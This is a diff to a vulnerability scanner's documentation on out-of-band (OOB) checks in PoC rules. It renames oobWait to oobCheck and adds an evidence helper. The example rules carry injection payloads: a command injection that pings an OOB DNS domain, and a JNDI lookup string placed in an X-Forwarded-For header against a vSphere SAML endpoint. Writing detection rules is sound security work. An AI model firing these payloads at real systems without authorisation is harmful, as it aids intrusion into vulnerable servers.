@@ -203,7 +203,8 @@ The PoC provides the `oob` variable by default, so you don't need to initialize 
 
 - `{{oob.HTTP}}`: OOB HTTP URL, usually used for `curl {{oob.HTTP}}`
 - `{{oob.DNS}}`: OOB DNS domain, usually used for `ping {{oob.DNS}}`
-- `oobWait(oob, protocol, timeout)`: wait for OOB hit (`protocol` can be `oob.ProtocolHTTP/oob.ProtocolDNS` or `"http"/"dns"`)
+- `oobCheck(protocol, timeout)`: wait for OOB hit (`protocol` can be `oob.ProtocolHTTP/oob.ProtocolDNS` or `"http"/"dns"`, recommended: dns=5, http=3)
+- `oobEvidence()`: get OOB evidence summary (protocol/count/last_at + recent hit snippets)
 
 #### OOB HTTP
 
@@ -229,7 +230,7 @@ rules:
           </param>
           </params>
         </methodCall>
-    expression: oobWait(oob, oob.ProtocolHTTP, 3)
+    expression: oobCheck(oob.ProtocolHTTP, 3)
 expression: r0()
 ```
 request package
@@ -263,7 +264,7 @@ rules:
     request:
       method: GET
       path: /cmd=`ping {{oob.DNS}}`
-    expression: oobWait(oob, oob.ProtocolDNS, 5)
+    expression: oobCheck(oob.ProtocolDNS, 5)
 expression: r0()
 ```
 request package
@@ -289,7 +290,7 @@ rules:
       path: /websso/SAML2/SSO/vsphere.local?SAMLRequest=
       headers:
         X-Forwarded-For: "${jndi://{{oob.DNS}}}"
-    expression: oobWait(oob, oob.ProtocolDNS, 5)
+    expression: oobCheck(oob.ProtocolDNS, 5)
 expression: r0()
 ```
 request package
